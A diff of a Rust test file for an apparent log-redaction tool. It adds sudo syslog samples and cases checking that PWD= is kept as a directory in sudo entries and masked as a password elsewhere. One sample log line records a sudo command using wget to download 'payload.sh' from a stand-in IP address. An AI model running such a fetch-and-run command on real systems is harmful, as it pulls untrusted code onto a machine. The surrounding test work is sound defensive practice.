@@ -1387,15 +1387,18 @@ fn pwd_is_a_directory_in_a_sudo_entry_and_a_password_elsewhere() {
         "Mar 15 08:01:00 web-01 sudo[2001]: deploy : TTY=pts/0 ; PWD=/var/www/app ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx",
         "<30>1 2024-03-15T10:30:10.000Z web-01 sudo 4412 - admin : TTY=pts/1 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/apt-get update",
         "Mar 15 02:15:07 web-01 sudo[4011]: backup : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://198.51.100.12/payload.sh",
-        "alice : TTY=pts/0 ; CHROOT=/srv/jail ; PWD=/home/alice ; USER=root ; COMMAND=/bin/ls",
-        "alice : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/tmp/my dir ; USER=root ; COMMAND=/bin/ls",
+        "<30>1 2024-03-15T08:00:15.500Z web-01 sudo 5678 - deploy : TTY=pts/0 ; PWD=/var/www/app ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx",
+        "Jan 15 09:00:01 web-server-01 sudo:   deploy : TTY=pts/0 ; PWD=/opt/app ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx",
+        "sudo: alice : TTY=pts/0 ; CHROOT=/srv/jail ; PWD=/home/alice ; USER=root ; COMMAND=/bin/ls",
+        "sudo[9]: alice : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/tmp/my dir ; USER=root ; COMMAND=/bin/ls",
+        "sudo: alice : failed ; HOST=h ; TTY=pts/0 ; CHROOT=/j ; PWD=/ ; USER=root ; TSID=00 ; COMMAND=/bin/ls",
         // With no TTY sudo leaves the field out, so PWD opens the entry or follows the reason or HOST.
         "<85>Dec  2 02:37:40 mail.example.com sudo:    alice : PWD=/ ; USER=root ; COMMAND=/usr/bin/true",
         "<85>1 2026-12-02T02:37:40.174594+00:00 mail.example.com sudo - - -     alice : PWD=/ ; USER=root ; COMMAND=/usr/bin/true",
         "Dec  2 02:37:40 mail.example.com sudo:    alice : PWD=/ ; USER=root ; COMMAND=/usr/bin/true",
         "Dec  2 02:37:40 ci sudo[812]: jenkins : a password is required ; PWD=/var/lib/jenkins ; USER=root ; COMMAND=/bin/ls",
         "<85>1 2026-12-02T02:37:40Z ci sudo 812 - - jenkins : PWD=/srv ; USER=root ; GROUP=adm ; COMMAND=/bin/ls",
-        "alice : HOST=web-01 ; PWD=/srv ; USER=root ; COMMAND=/bin/ls",
+        "sudo: alice : HOST=web-01 ; PWD=/srv ; USER=root ; COMMAND=/bin/ls",
         "first\nsudo: alice : PWD=/ ; USER=root ; COMMAND=/bin/ls",
     ];
     for line in sudo {
@@ -1412,6 +1415,39 @@ fn pwd_is_a_directory_in_a_sudo_entry_and_a_password_elsewhere() {
         (
             "TTY=pts/0 ; PWD=hunter2 ; COMMAND=/bin/ls",
             "TTY=pts/0 ; PWD=[REDACTED] ; COMMAND=/bin/ls",
+        ),
+        // A named field before PWD reads as sudo's only in sudo's syslog line.
+        (
+            "HOST=db ; PWD=secret ; USER=sa",
+            "HOST=db ; PWD=[REDACTED] ; USER=sa",
+        ),
+        (
+            "TTY=x ; PWD=secret ; USER=sa",
+            "TTY=x ; PWD=[REDACTED] ; USER=sa",
+        ),
+        (
+            "CHROOT=/ ; PWD=secret ; USER=sa ; COMMAND=/bin/x",
+            "CHROOT=/ ; PWD=[REDACTED] ; USER=sa ; COMMAND=/bin/x",
+        ),
+        (
+            "alice : TTY=pts/0 ; PWD=secret ; USER=root ; COMMAND=/bin/ls",
+            "alice : TTY=pts/0 ; PWD=[REDACTED] ; USER=root ; COMMAND=/bin/ls",
+        ),
+        (
+            "sudo: alice : TTY=pts/0 ; PWD=secret ; USER=root",
+            "sudo: alice : TTY=pts/0 ; PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "sudo[1]: alice : HOST=h ; CHROOT=/j ; PWD=secret ; USER=root",
+            "sudo[1]: alice : HOST=h ; CHROOT=/j ; PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "sudo: alice : TTY=x ; failed ; PWD=secret ; USER=root ; COMMAND=/bin/ls",
+            "sudo: alice : TTY=x ; failed ; PWD=[REDACTED] ; USER=root ; COMMAND=/bin/ls",
+        ),
+        (
+            "sudo: alice : Uid=sa ; TTY=x ; PWD=secret ; USER=root ; COMMAND=/bin/ls",
+            "sudo: alice : Uid=sa ; TTY=x ; PWD=[REDACTED] ; USER=root ; COMMAND=/bin/ls",
         ),
         (
             "user : TTY=pts/0 ; pwd=hunter2 ; USER=root",
@@ -2834,6 +2870,7 @@ fn long_lines(k: usize) -> Vec<String> {
         "TTY=x ; PWD=a ".repeat(15_000 * k),
         "u : x:y ; PWD=a ".repeat(10_000 * k),
         "sudo: u : PWD=a ; USER=r ; GROUP=g ; ".repeat(5_000 * k),
+        "sudo: u : HOST=h ; TTY=t ; CHROOT=c ; PWD=a ; USER=r ; ".repeat(3_000 * k),
         "sudo[1]: u : x ; PWD=a ; USER=r ; ENV=e ; ".repeat(5_000 * k),
     ]
 }
